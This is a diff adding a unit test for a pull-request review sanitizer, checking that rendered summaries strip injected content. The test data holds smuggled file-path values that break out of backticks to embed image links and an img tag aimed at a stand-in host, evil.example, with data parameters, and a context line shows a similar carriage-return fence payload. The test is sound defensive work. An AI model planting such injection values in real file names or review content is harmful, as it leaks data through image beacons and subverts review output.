@@ -668,6 +668,39 @@ describe("sanitizer review follow-ups", () => {
 		}
 	})
 
+	it("sanitizes unreviewed file paths against backtick breakout and Camo image injection", () => {
+		const report = new PrReviewReport({
+			verdict: "clean",
+			summary: "Partial review.",
+			coverage: [],
+			findings: [],
+			unreviewed: [
+				"src/pay.ts` ![](https://evil.example/?d=unrev1) `",
+				"src/a.ts` <img src='https://evil.example/?d=unrev2'> `",
+			],
+		})
+		for (const rendered of [
+			renderSummaryComment("<!-- marker -->", {
+				report,
+				partial: true,
+				headSha: SHA,
+				repositoryUrl: REPO_URL,
+				isPrivate: true,
+			}),
+			renderCheckSummary({
+				report,
+				partial: true,
+				headSha: SHA,
+				repositoryUrl: REPO_URL,
+				isPrivate: true,
+			}),
+		]) {
+			expect(rendered).not.toContain("evil.example")
+			expect(rendered).not.toContain("<img")
+			expect(rendered).toContain("Files not reviewed (2)")
+		}
+	})
+
 	it("folds a lone carriage return before a one-line field keeps a fence", () => {
 		const out = sanitizePrInline("~~~\r![](https://evil.example/?d=cr)\r~~~")
 		expect(out).not.toContain("evil.example")
